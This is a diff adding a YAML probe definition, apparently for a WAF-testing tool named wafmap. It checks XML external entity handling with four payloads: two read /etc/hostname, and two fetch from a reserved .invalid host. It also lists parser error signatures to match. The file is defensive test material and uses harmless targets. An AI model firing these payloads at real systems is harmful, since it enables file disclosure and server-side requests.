@@ -1,0 +1,41 @@
+schema_version: "1"
+id: xxe
+version: "1.0.0"
+author: wafmap
+license: Apache-2.0
+references:
+  - "https://owasp.org/www-community/vulnerabilities/XML_External_Entity_(XXE)_Processing"
+  - "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html"
+min_wafmap_version: "1.1.0"
+tags: [xxe, xml, injection]
+
+name: XXE
+description: >
+  XML documents that declare an external entity, the way XML external entity injection
+  makes a parser read a local file or fetch a URL. The file is a harmless one and the
+  URL is a reserved name that never resolves.
+cwe: "Improper Restriction of XML External Entity Reference (CWE-611)"
+mitre_ttps:
+  - "T1190: Exploit Public-Facing Application"
+request:
+  method: GET
+  param: "xml"
+match_criteria:
+  error_signatures:
+    - "SAXParseException"
+    - "XMLSyntaxError"
+    - "DOCTYPE is disallowed"
+    - "External Entity"
+payloads:
+  - id: external_file
+    payload: '<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/hostname">]><a>&x;</a>'
+    description: An external entity that reads a local file
+  - id: external_url
+    payload: '<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "http://wafmap.invalid/x">]><a>&x;</a>'
+    description: An external entity that fetches a URL
+  - id: parameter_entity
+    payload: '<?xml version="1.0"?><!DOCTYPE a [<!ENTITY % p SYSTEM "http://wafmap.invalid/p.dtd"> %p;]><a/>'
+    description: A parameter entity that loads an external DTD
+  - id: xinclude
+    payload: '<a xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hostname"/></a>'
+    description: An XInclude that reads a local file, for parsers that block DOCTYPE
